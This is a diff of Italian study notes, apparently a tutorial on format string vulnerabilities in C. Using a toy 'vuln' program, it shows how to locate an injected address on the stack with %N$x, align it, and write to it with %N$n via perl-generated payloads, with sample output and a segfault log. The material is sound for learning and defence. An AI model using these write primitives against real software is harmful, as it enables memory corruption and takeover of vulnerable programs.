@@ -102,6 +102,7 @@ Anche in questo esempio `snprintf` andrà a leggere i 3 argomenti pushati sullo 
 ## Leggere lo stack
 Consideriamo il codice:
 ```
+//vuln.c
 #include <stdio.h>
 
 int main (int argc, char* argv[]) {
@@ -191,8 +192,38 @@ L'idea non è a caso: con `%n` è stata tentata la scrittura di un valore (il nu
 
 Come exploitare questo comportamento?
 1. mettere sullo stack l'indirizzo della cella target da modificare
-2. usare `%x` e `%N$x` per trovare **dove si trova** questo indirizzo
-3. usare `%n` in quella posizione (dell'indirizzo) per caricare un valore nella cella target
+2. usare `%x` e `%N\$x` per trovare **dove si trova** questo indirizzo
+3. data N la posizione (dell'indirizzo) trovata al punto 2, usare `%N\$n` per caricare un valore nella cella target (mi spiego meglio: sai che l'indirizzo target è ad una certa posizione N, usando `\n` vai a caricare il count di tutto quello che hai stampato all'interno proprio di quell'indirizzo). 
+Ok, spiegato così so già che tra 5 minuti me lo dimentico, serve uno schema. Torniamo qua:
+```
+INDIRIZZI ALTI
+
+        |----------------------| 
+        |        %x%x%x%x      | 
+        |----------------------| 
+        |          AAAA        | numero N               
+|------>|----------------------| 
+|       |          robaN-1     | %x, numero N-1     
+|       |----------------------|         
+|       |          ...         |         
+|       |----------------------|         
+|       |          roba2       | %x, numero 2      
+|       |----------------------|         
+|       |          roba1       | %x, numero 1    
+|       |----------------------|         
+--------| *"AAAA %x %x ... %x" |             
+        |----------------------|
+
+INDIRIZZI BASSI
+```
+Se lancio il comando `$ ./vuln "AAAA %3\$x"` stampo roba1, se lancio `$ ./vuln "AAAA %2\$x"` stampo roba2, se lancio `$ ./vuln "AAAA %N-1\$x"` stampo robaN-1 (ricorda che funziona uguale anche senza AAAA, cioè AAAA serve solo come flag, e ovviamente essendo parte della format string che usiamo per stampare i valori esadecimali viene stampata anche AAAA).
+
+Ora arriviamo a `$ ./vuln "AAAA %N\$x"`, che stampa AAAA (sperando sia allineata, altrimenti basta aggiungere qualche altro carattere, esempio "AAAA00 %N+1\$x" in modo che le quattro AAAA vengano "spinte" piu in alto sullo stack ma siano esattamente allineate secondo il giusto offset).
+> Ricorda: lo stack, come tutta la memoria, è indirizzata al byte, ma noi stiamo interpretando questi come indirizzi di registri da 4 byte: è il modo in cui la stiamo usando noi.
+> 
+> Inoltre, ricorda che x86 è Little Endian
+
+Trovato N, se lanciamo `$ ./vuln "AAAA %N\$n"` non stiamo piu stampando con `\x`, ma stiamo prendendo AAAA come fosse un indirizzo di memoria e andiamo a mettere dentro esso il numero di caratteri stampanti dalla funzione printf. Immagina ora che AAAA sia un indirizzo di memoria valido: stiamo caricando direttamente in 0x41414141 (AAAA) un valore!
 
 ### Domanda 1: in pratica, come scrivere un indirizzo sullo stack usando solo una format string? Fin'ora l'unica cosa che abbiamo scritto è AAAA
 Per facilitarci, useremo ~Python~ Perl per generare caratteri non printabili:
@@ -203,7 +234,8 @@ $ ./vuln "$(perl -e 'print "AAAA%1\$n" ')"
 >```
 > $ ./vuln "`python -c 'print "AAAA%2\$n"'`"
 >
-> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo
+> // $comando1 "argomento output comando2"
 > // - -c : esegue direttamente l'istruzione (senza sorgente)
 > // - print : stampa caratteri
 >  
@@ -211,16 +243,81 @@ $ ./vuln "$(perl -e 'print "AAAA%1\$n" ')"
 > Il supporto a python2 è stato interrotto nel 2020 (questa versione di python). Ma usando python3:
 > ```
 > $ ./vuln "`python3 -c 'print("AAAA %3$n ")'`"
-> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo $comando1 "argomento output comando2"
+> // In Linux, quando scrivi $comando1 "argomento `comando2`" è come se stessi scrivendo
+> // $comando1 "argomento output comando2"
 > ```
 > il comando sopra NON GENERA raw bytes, bensì caratteri Unicode che vengono interpretati, di conseguenza cambiando il valore dell'indirizzo. Facciamo che usiamo perl, che stampa bytes
 > grezzi esattamente come li abbiamo definiti.
 
-Quindi, per stampare lo specifico indirizzo target (ad esempio):
+Quindi, per stampare lo specifico **indirizzo target 0xBFFFFF6CC** (ad esempio):
 ```
 $ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF %1\$n" ')"
 ```
-### Domanda 2: con %n possiamo scrivere solo il numero di caratteri che abbiamo stampato fin'ora. Come possiamo quindi stampare un numero arbitrario a nostra scelta?
+### Domanda 2: come troviamo il target sullo stack?
+La risposta è: dipende dalla funzione di stampa che stiamo cercando di exploitare. Continuiamo ad usare l'eseguibile vuln, che usa `printf()`: come già descritto sopra, possiamo cercare l'indirizzo target usando il `for` o istruzioni usate sopra per stampare offset per offset. Ad esempio:
+```
+...
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF %150\$x "')"
+▒▒▒▒ fff6cc00
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF %151\$x "')"
+▒▒▒▒ 312520bf
+...
+```
+Mh, l'indirizzo lo abbiamo trovato ma non è allineato, la situazione al momento è questa:
+```
+INDIRIZZI ALTI
+
+        |-------------------------------| 
+        |        %x%x%x%x               | 
+        |-------------------------------| 
+        |       \31\25\20\bf            | %x, numero 151               
+|------>|-------------------------------| 
+|       |       \ff\f6\cc\00            | %x, numero 150     
+|------>|-------------------------------|         
+|       |          ...                  | altre 149 celle            
+|       |-------------------------------|         
+--------| *"\xCC\xF6\xFF\xBF %151\$x "  |          
+        |-------------------------------|
+
+INDIRIZZI BASSI
+```
+Aggiungiamo un carattere a caso in coda in modo shiftare tutto verso il basso di 1 byte (la stringa è più grande, occupa più spazio quindi viene allocato un pezzo di stack in più per essa verso il basso):
+```
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF\01 %151\$x "')"
+▒▒▒▒ 31252001
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF\01 %150\$x "')"
+▒▒▒▒ bffff6cc 
+```
+```
+INDIRIZZI ALTI
+
+        |-------------------------------| 
+        |        %x%x%x%x               | 
+        |-------------------------------| 
+        |       \31\25\20\01            | %x, numero 151               
+|------>|-------------------------------| 
+|       |       \bf\ff\f6\cc\           | %x, numero 150     
+|------>|-------------------------------|         
+|       |          ...                  | altre 149 celle            
+|       |-------------------------------|         
+--------| *"\xCC\xF6\xFF\xBF %151\$x "  |          
+        |-------------------------------|
+
+INDIRIZZI BASSI
+```
+Perfetto! ora se lanciamo:
+```
+$ ./vuln "$(perl -e 'print "\xCC\xF6\xFF\xBF\01 %150\$n "')"
+Segmentation fault (core dumped)
+$ sudo dmesg
+...
+[65942.587715] vuln[104423]: segfault at bffff6cc ip 00000000f7dd418f sp 00000000ffffc370 error 6 in libc.so.6[f7d97000+187000] likely on CPU 1 (core 1, socket 0)
+...
+```
+è stata tentata un'operazione di upload all'indirizzo target!
+> **Nota bene**: error 6 nei log di dmesg significa PROT_WRITE su una pagina senza permesso di scrittura.
+
+### Domanda 3: con %n possiamo scrivere solo il numero di caratteri che abbiamo stampato fin'ora. Come possiamo quindi stampare un numero arbitrario a nostra scelta?
 Useremo il segnaposto `%c` e la _minimum field width_: in pratica con il comando:
 ```
 printf("|%050c|\n", 0x44);
